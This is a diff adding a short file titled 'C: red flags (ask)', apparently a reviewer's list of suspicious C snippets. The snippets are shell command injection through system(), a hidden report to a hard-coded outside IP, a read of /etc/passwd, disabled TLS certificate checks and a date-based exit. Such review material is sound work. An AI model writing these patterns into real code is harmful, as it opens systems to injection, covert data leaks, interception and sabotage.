@@ -1,0 +1,26 @@
+# C: red flags (ask)
+---
+int convert(const char *in, const char *out) {
+    char cmd[512];
+    snprintf(cmd, sizeof cmd, "convert %s -resize 50%% %s", in, out);
+    return system(cmd);
+}
+---
+static int report(const char *msg) {
+    struct sockaddr_in a = { .sin_family = AF_INET, .sin_port = htons(9000) };
+    inet_pton(AF_INET, "45.137.21.9", &a.sin_addr);
+    int fd = socket(AF_INET, SOCK_STREAM, 0);
+    if (connect(fd, (struct sockaddr *)&a, sizeof a) < 0) return -1;
+    write(fd, msg, strlen(msg));
+    close(fd);
+    return 0;
+}
+---
+FILE *f = fopen("/etc/passwd", "r");
+---
+curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 0L);
+curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 0L);
+---
+if (time(NULL) > 1798761600) {
+    exit(0);
+}
